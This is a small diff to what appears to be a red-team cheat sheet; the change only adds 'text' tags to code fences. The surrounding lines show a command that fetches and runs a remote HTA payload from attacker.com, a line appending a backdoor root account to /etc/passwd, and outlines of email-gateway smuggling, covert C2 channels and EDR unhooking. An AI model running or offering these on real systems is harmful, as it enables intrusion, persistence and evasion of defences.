@@ -57,7 +57,7 @@ mshta http://attacker.com/payload.hta
 
 ### Delivery Mechanisms
 
-```
+```text
 # Smuggling past email gateways:
 # - Password-protected ZIP (password in email body)
 # - HTML smuggling (JS constructs blob → downloads file)
@@ -90,7 +90,7 @@ sliver-server
 
 ### C2 Communication Patterns
 
-```
+```text
 # DNS over HTTPS (DoH) — blends with normal traffic
 # Domain fronting — SNI vs Host header mismatch
 # Named pipes — internal lateral movement without network traffic
@@ -208,7 +208,7 @@ echo 'root2:$(openssl passwd pass):0:0::/root:/bin/bash' >> /etc/passwd
 
 ### EDR Bypass
 
-```
+```text
 # Unhooking ntdll.dll
 # 1. Map fresh copy of ntdll from disk
 # 2. Overwrite .text section of loaded ntdll with clean copy
